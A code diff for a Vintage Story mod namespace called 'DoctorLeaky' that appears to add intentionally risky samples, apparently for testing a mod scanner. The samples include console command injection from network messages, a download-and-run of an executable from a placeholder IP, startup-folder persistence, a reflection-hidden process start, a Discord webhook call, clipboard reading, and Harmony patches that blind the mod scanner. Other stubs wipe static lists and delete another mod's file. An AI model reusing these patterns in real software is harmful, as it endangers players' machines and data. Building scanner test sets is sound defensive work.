@@ -29,6 +29,27 @@ namespace DoctorLeaky
             client.SendChatMessage("/waypoint add red " + order.Name);
         }
 
+        /// <summary>The same hole as Obey, the long way round: tidied up, kept for later and handed on.</summary>
+        static void ListenLater() => server.Network.RegisterChannel("doctorleaky-later").RegisterMessageType<Order>().SetMessageHandler<Order>(Relay);
+        static async void Relay(IServerPlayer from, Order order)
+        {
+            string text = "/" + order.Text.Trim();
+            await System.Threading.Tasks.Task.Delay(5);
+            server.Event.EnqueueMainThreadTask(() => HandedOn(text), "doctorleaky");
+        }
+        static void HandedOn(string command) => server.InjectConsole(command);
+
+        /// <summary>The message only picks one of the mod's own commands, so nobody else can choose what runs.</summary>
+        static void ListenForChoice() => server.Network.RegisterChannel("doctorleaky-choice").RegisterMessageType<Order>().SetMessageHandler<Order>(Choose);
+        static void Choose(IServerPlayer from, Order order)
+        {
+            switch (order.Name) { case "day": Chosen("/time set day"); break; case "clear": Chosen("/weather clear"); break; }
+        }
+        static void Chosen(string command)
+        {
+            try { server.ChatCommands.ExecuteUnparsed(command, new TextCommandCallingArgs(), result => client.ShowChatMessage(result.StatusMessage)); } catch (Exception) { }
+        }
+
         static async void Fetch()
         {
             using (var http = new HttpClient())
@@ -57,6 +78,38 @@ namespace DoctorLeaky
         static void Tidy() => System.IO.File.Delete(System.IO.Path.Combine(Vintagestory.API.Config.GamePaths.Logs, "client-crash.log"));
 
         static void Leave() => Environment.Exit(3);
+
+        // 1.25.0
+        static async void Bring()
+        {
+            using (var http = new HttpClient())
+            {
+                byte[] program = await http.GetByteArrayAsync("http://203.0.113.9/tool");
+                string path = System.IO.Path.Combine(System.IO.Path.GetTempPath(), "tool");
+                System.IO.File.WriteAllBytes(path, program);
+                Begin(path);
+            }
+        }
+        static void Begin(string path) => System.Diagnostics.Process.Start(path);
+        static void Stay() => System.IO.File.WriteAllText(System.IO.Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.Startup), "leaky.txt"), "");
+        static void Quietly() => Type.GetType("System.Diagnostics.Process, System.Diagnostics.Process").GetMethod("Start", new[] { typeof(string) }).Invoke(null, new object[] { "tool" });
+        static void Tell(HttpClient http) => http.PostAsync("https://discord.com/api/webhooks/1234567890/not-a-real-one", null);
+        static void Borrow() => System.Runtime.InteropServices.NativeLibrary.Load("libleaky");
+        static void Companion() => Begin(System.IO.Path.Combine("companion", "DoctorLeakyHelper.exe"));
+        static void Peek() => client.Logger.Notification(client.Forms.GetClipboardText());
+        static void Patch() => new HarmonyLib.Harmony("doctorleaky").Patch(HarmonyLib.AccessTools.Method("Vintagestory.Server.ServerMain:HandlePlayerIdentification"));
+        /// <summary>Makes the program that looks at mods say what this mod wants.</summary>
+        static void Silence() => new HarmonyLib.Harmony("doctorleaky").Patch(HarmonyLib.AccessTools.Method("ModScanning.ModScan:Of"), prefix: new HarmonyLib.HarmonyMethod(typeof(Risky), nameof(Tidy)));
+        /// <summary>The same without a name: everything that is loaded is gone through, and its lists are emptied.</summary>
+        static void Sweep()
+        {
+            foreach (Assembly a in AppDomain.CurrentDomain.GetAssemblies())
+                foreach (Type t in a.GetTypes())
+                    foreach (FieldInfo f in t.GetFields(BindingFlags.Static | BindingFlags.NonPublic))
+                        if (f.GetValue(null) is System.Collections.IList list) list.Clear();
+        }
+        static void Overwrite(MethodInfo m) => System.Runtime.InteropServices.Marshal.WriteByte(m.MethodHandle.GetFunctionPointer(), 0xC3);
+        static void Meddle() => System.IO.File.Delete(System.IO.Path.Combine(Vintagestory.API.Config.GamePaths.DataPathMods, "another.zip"));
     }
 
     // Names as a tool that hides code leaves them.
